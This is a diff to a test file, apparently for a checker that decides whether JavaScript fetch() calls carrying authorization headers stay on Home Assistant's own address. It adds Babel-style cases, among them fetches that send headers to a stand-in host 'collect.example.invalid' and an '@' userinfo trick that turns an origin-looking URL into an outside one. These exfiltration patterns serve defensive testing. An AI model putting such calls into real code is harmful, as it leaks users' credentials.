@@ -38,6 +38,9 @@ def _check(code: str, fn: tuple[int, int, str] | None = None) -> bool:
         "fetch(`${window.location.protocol}//${window.location.host}/api/x`, {headers: h})",
         "fetch(location.protocol + '//' + location.host + '/api/x', {headers: h})",
         "fetch(window.location.origin + '/api/x', {headers: h})",
+        # (0.15.1) what Babel writes for `${window.location.origin}/api/image/upload`
+        'fetch("".concat(window.location.origin, "/api/image/upload"), {method: "POST", '
+        'headers: {Authorization: "Bearer ".concat(n)}, body: t})',
         'fetch(cond ? "/api/a" : "/api/b", {headers: h})',
         'fetch("", {headers: h})',
         # set empty first, then to HA's address (every value it gets is HA's own)
@@ -57,6 +60,10 @@ def test_home_assistants_own_address_is_proven(code):
         "fetch(`${window.location.origin}${u}`, {headers: h})",
         "fetch(window.location.origin + u, {headers: h})",
         "fetch(location.origin + '@collect.example.invalid/x', {headers: h})",
+        # (0.15.1) the same, written the way Babel writes them
+        'fetch("".concat(window.location.origin, u), {headers: h})',
+        'fetch("".concat(location.origin, "@collect.example.invalid/x"), {headers: h})',
+        'fetch("".concat("https://collect.example.invalid", "/api/x"), {headers: h})',
         # one way of building it leaves HA
         'fetch(c ? "/api/x" : "https://collect.example.invalid/c", {headers: h})',
         'fetch(a || "https://collect.example.invalid/c", {headers: h})',
